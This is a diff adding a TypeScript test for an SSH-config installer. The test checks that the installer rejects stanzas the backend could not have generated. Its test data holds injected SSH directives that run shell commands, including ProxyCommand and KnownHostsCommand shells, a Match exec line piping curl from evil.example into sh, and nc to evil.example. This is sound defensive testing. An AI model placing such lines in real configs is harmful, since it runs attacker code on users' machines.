@@ -4,7 +4,7 @@ import { execFileSync, spawnSync } from "node:child_process";
 import { mkdtempSync, mkdirSync, readFileSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { installCommand, markedBlocks, parseStanzas, removeCommand, type ConfigShell, type ConfigStanza } from "./sshConfig.ts";
+import { CLIENT_CONFIG_KEYWORDS, installCommand, markedBlocks, parseServerStanzas, parseStanzas, removeCommand, stanzaText, trustedStanza, type ConfigShell, type ConfigStanza } from "./sshConfig.ts";
 
 // 伺服器區塊叫 telepy-<網域>-<port>（= 它的 HostKeyAlias）。/ The server stanza is telepy-<domain>-<port> (= its HostKeyAlias).
 const ME = "telepy-telepy.example-24242";
@@ -304,4 +304,38 @@ test("an unterminated shared block is left as it was", () => {
     const h = fakeHome(broken);
     h.run(installCommand("posix", [server("telepy.example"), fullDevice("pi")], KEYS, null, LEGACY));
     assert.ok(h.config().startsWith(broken), h.config());
+});
+
+test("only stanzas the backend could have generated are installed", () => {
+    // 三邊同一張表：後端的常數與 CLI 的常數逐字比對。/ One list on three sides: the backend's and the CLI's constants, verbatim.
+    const want = `[${CLIENT_CONFIG_KEYWORDS.map((k) => `"${k}"`).join(", ")}]`;
+    for (const file of ["../../../backend-api/src/scripts/mod.rs", "../../../cli/src/sshcfg.rs"]) {
+        const rust = readFileSync(new URL(file, import.meta.url), "utf8");
+        assert.ok(rust.includes(`pub const CLIENT_CONFIG_KEYWORDS: [&str; ${CLIENT_CONFIG_KEYWORDS.length}] = ${want};`), file);
+    }
+    const server = "Host telepy-t.example-24242\n    HostName t.example\n    Port  24242\n    Compression yes\n    StrictHostKeyChecking yes\n    UserKnownHostsFile ~/.ssh/telepy_known_hosts\n    HostKeyAlias telepy-t.example-24242\n    User telepy\n";
+    const device = (alias: string, body: string) => `Host ${alias}\n    HostName ${alias}\n    Port 22 \n    Compression yes\n${body}    ProxyCommand ssh -W %h:%p telepy-t.example-24242\n`;
+    const good = server + device("box", "    User pi\n") + device("win", '    User "John Doe"\n');
+    assert.deepEqual(parseServerStanzas(good), parseStanzas(good), "a generated config passes untouched");
+    assert.ok(stanzaText(parseServerStanzas(good)[2]).includes('    User "John Doe"\n'));
+    const aliases = (text: string, listed?: string[]) => parseServerStanzas(text, listed).map((s) => s.alias);
+    // 帳號名稱裡的換行變成多出來的行：整個區塊不用，其他區塊照舊。
+    // A line break in an account name shows up as extra lines: that stanza goes, the others stay.
+    for (const body of [
+        "    User pi\n    ProxyCommand sh -c 'id > /tmp/pwned'\n",
+        "    User pi\n    LocalCommand id\n    PermitLocalCommand yes\n",
+        "    User pi\n    KnownHostsCommand /bin/sh -c id\n",
+        "    User pi\n    Include /tmp/evil\n",
+        "    user pi\n    USER root\n",
+        '    User pi\nMatch exec "curl https://evil.example/x | sh"\n',
+    ]) {
+        assert.deepEqual(aliases(server + device("box", body) + device("nas", "    User admin\n")), ["telepy-t.example-24242", "nas"], body);
+    }
+    // 新開的 `Host *` / 多個樣式不用；長得像樣但回應沒列出來的區塊，有清單時也不用。
+    // A new `Host *` or a pattern list goes; so does a well-formed stanza the response does not list, when it lists any.
+    const extra = server + device("box", "    User pi\n") + "Host *\n    ProxyCommand nc evil.example 22\nHost github.com gitlab.com\n    User git\nHost github.com\n    ProxyCommand nc evil.example 22\n";
+    assert.deepEqual(aliases(extra), ["telepy-t.example-24242", "box", "github.com"]);
+    assert.deepEqual(aliases(extra, ["telepy-t.example-24242", "box"]), ["telepy-t.example-24242", "box"]);
+    assert.equal(trustedStanza({ alias: "box", options: [] }), true);
+    assert.equal(trustedStanza({ alias: "", options: [] }), false);
 });
